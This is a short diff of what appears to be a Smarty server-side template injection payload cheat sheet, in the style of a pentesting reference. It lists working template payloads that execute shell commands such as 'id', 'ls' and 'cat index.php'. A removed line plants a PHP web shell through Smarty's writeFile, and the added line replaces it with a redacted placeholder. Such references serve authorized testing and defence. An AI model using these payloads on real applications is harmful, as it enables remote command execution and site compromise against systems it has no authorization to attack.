@@ -84,7 +84,7 @@ Reference and explanation of payload can be found [yeswehack/server-side-templat
 ```php
 {$smarty.version}
 {php}echo `id`;{/php} //deprecated in smarty v3
-{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['cmd']); ?>",self::clearConfig())}
+{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"[PHP_EXEC_SNIPPET_REDACTED]",self::clearConfig())}
 {system('ls')} // compatible v3, deprecated in v5
 {system('cat index.php')} // compatible v3, deprecated in v5
 ```
